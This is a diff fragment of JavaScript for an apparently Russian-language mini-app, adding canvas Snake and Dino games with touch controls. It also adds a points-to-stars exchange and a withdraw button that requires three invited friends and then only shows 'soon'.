+      for (let i=0;i<=20;i++){ sx.beginPath(); sx.moveTo(i*CELL,0); sx.lineTo(i*CELL,320); sx.stroke(); sx.beginPath(); sx.moveTo(0,i*CELL); sx.lineTo(320,i*CELL); sx.stroke(); }
+      sx.fillStyle = '#ec4899'; sx.beginPath(); sx.arc(food.x*CELL+CELL/2, food.y*CELL+CELL/2, CELL/2-2, 0, Math.PI*2); sx.fill();
+      snake.forEach((s,i)=>{ sx.fillStyle = i===0 ? '#34d399' : '#10b981'; sx.beginPath(); sx.roundRect(s.x*CELL+1, s.y*CELL+1, CELL-2, CELL-2, 4); sx.fill(); });
+    }
+    function snakeStep() {
+      const head = {x:snake[0].x + sdir.x, y:snake[0].y + sdir.y};
+      if (head.x<0||head.x>=COLS||head.y<0||head.y>=ROWS||snake.some(s=>s.x===head.x&&s.y===head.y)) { stopSnake(); return; }
+      snake.unshift(head);
+      if (head.x===food.x && head.y===food.y) {
+        snakeScore++; $('snakeScore').textContent = snakeScore;
+        food = {x:Math.floor(Math.random()*COLS), y:Math.floor(Math.random()*ROWS)};
+      } else snake.pop();
+      drawSnake();
+    }
+    function startSnake() {
+      if (snakeRunning) return;
+      snake = [{x:10,y:10}]; sdir = {x:1,y:0}; food = {x:15,y:10};
+      snakeScore = 0; $('snakeScore').textContent = 0;
+      snakeRunning = true; snakeLoop = setInterval(snakeStep, 140);
+    }
+    function stopSnake() {
+      snakeRunning = false; clearInterval(snakeLoop);
+      toast('Змейка: ' + snakeScore + ' очков');
+      points += snakeScore; savePoints();
+      haptic('heavy');
+    }
+    $('snakeStart').onclick = startSnake;
+    $('snakeReset').onclick = () => { clearInterval(snakeLoop); snakeRunning=false; snake=[{x:10,y:10}]; snakeScore=0; $('snakeScore').textContent=0; drawSnake(); };
+    document.querySelectorAll('#game-snake .dpad-btn').forEach(btn => {
+      btn.onclick = () => {
+        const d = btn.dataset.dir;
+        if (d === 'up' && sdir.y !== 1) sdir = {x:0,y:-1};
+        if (d === 'down' && sdir.y !== -1) sdir = {x:0,y:1};
+        if (d === 'left' && sdir.x !== 1) sdir = {x:-1,y:0};
+        if (d === 'right' && sdir.x !== -1) sdir = {x:1,y:0};
+        haptic('light');
+      };
+    });
+    let touchStart = null;
+    sc.addEventListener('touchstart', e => { touchStart = {x:e.touches[0].clientX, y:e.touches[0].clientY}; }, {passive:true});
+    sc.addEventListener('touchend', e => {
+      if (!touchStart) return;
+      const dx = e.changedTouches[0].clientX - touchStart.x;
+      const dy = e.changedTouches[0].clientY - touchStart.y;
+      if (Math.abs(dx) > Math.abs(dy)) {
+        if (dx > 20 && sdir.x !== -1) sdir = {x:1,y:0};
+        else if (dx < -20 && sdir.x !== 1) sdir = {x:-1,y:0};
+      } else {
+        if (dy > 20 && sdir.y !== -1) sdir = {x:0,y:1};
+        else if (dy < -20 && sdir.y !== 1) sdir = {x:0,y:-1};
+      }
+      touchStart = null;
+    });
+    drawSnake();
+
+    /* ДИНОЗАВРИК */
+    const dc = $('dinoCanvas'); const dx2 = dc.getContext('2d');
+    let dinoY = 140, dinoV = 0, dinoRunning = false, dinoLoop = null, dinoScore = 0;
+    let obstacles = [], frame = 0, groundY = 150;
+    const GRAVITY = 0.7, JUMP = -9;
+
+    function drawDino() {
+      dx2.fillStyle = '#0b0e18'; dx2.fillRect(0,0,320,180);
+      dx2.fillStyle = 'rgba(255,255,255,.08)'; dx2.fillRect(0, groundY, 320, 2);
+      dx2.fillStyle = '#34d399'; dx2.beginPath(); dx2.roundRect(40, dinoY, 26, 30, 6); dx2.fill();
+      dx2.fillStyle = '#0b0e18'; dx2.beginPath(); dx2.arc(60, dinoY+10, 3, 0, Math.PI*2); dx2.fill();
+      dx2.fillStyle = '#ec4899';
+      obstacles.forEach(o => { dx2.beginPath(); dx2.roundRect(o.x, groundY-26, 12, 26, 3); dx2.fill(); dx2.beginPath(); dx2.roundRect(o.x-6, groundY-18, 8, 12, 3); dx2.fill(); });
+      dx2.fillStyle = 'rgba(255,255,255,.6)'; dx2.font = '12px system-ui';
+      dx2.fillText('SCORE ' + dinoScore, 10, 20);
+    }
+    function dinoStep() {
+      frame++;
+      dinoV += GRAVITY; dinoY += dinoV;
+      if (dinoY > 140) { dinoY = 140; dinoV = 0; }
+      if (frame % 60 === 0) obstacles.push({x:330});
+      obstacles.forEach(o => o.x -= 5);
+      obstacles = obstacles.filter(o => o.x > -20);
+      for (const o of obstacles) { if (o.x < 66 && o.x + 12 > 40 && dinoY + 30 > groundY-26) { stopDino(); return; } }
+      if (frame % 30 === 0) { dinoScore++; $('dinoScore').textContent = dinoScore; }
+      drawDino();
+    }
+    function jump() { if (dinoY >= 139.5) dinoV = JUMP; }
+    function startDino() {
+      if (dinoRunning) return;
+      dinoY = 140; dinoV = 0; obstacles = []; frame = 0; dinoScore = 0;
+      $('dinoScore').textContent = 0; dinoRunning = true;
+      dinoLoop = setInterval(dinoStep, 30);
+    }
+    function stopDino() {
+      dinoRunning = false; clearInterval(dinoLoop);
+      toast('Динозаврик: ' + dinoScore + ' очков');
+      points += dinoScore; savePoints();
+      haptic('heavy');
+    }
+    $('dinoStart').onclick = startDino;
+    $('dinoReset').onclick = () => { clearInterval(dinoLoop); dinoRunning=false; dinoY=140; dinoV=0; obstacles=[]; frame=0; dinoScore=0; $('dinoScore').textContent=0; drawDino(); };
+    document.querySelectorAll('#game-dino .dpad-btn').forEach(btn => { btn.onclick = jump; });
+    dc.addEventListener('touchstart', e => { e.preventDefault(); jump(); }, {passive:false});
+    dc.addEventListener('mousedown', jump);
+    drawDino();
+
+    /* ===== ВЫВОД ===== */
+    $('convertPoints').onclick = () => {
+      if (points < 50) { toast('Нужно минимум 50 очков'); return; }
+      const starsGained = Math.floor(points / 100) || 1;
+      points -= 50; stars += starsGained; savePoints(); saveStars();
+      $('withdrawNotice').textContent = `Обменяно 50 очков → ${starsGained} ⭐`;
+      $('withdrawNotice').classList.add('show');
+      toast('+ ' + starsGained + ' ⭐');
+    };
+    $('withdrawBtn').onclick = () => {
+      if (refs < 3) {
+        $('withdrawNotice').textContent = `Пригласи ещё ${3 - refs} друзей, чтобы открыть вывод`;
+        $('withdrawNotice').classList.add('show');
+        toast('Нужно 3 друга');
+        return;
+      }
+      $('withdrawNotice').textContent = 'Вывод откроется soon';
+      $('withdrawNotice').classList.add('show');
+      toast('soon');
     };
   </script>
 </body>
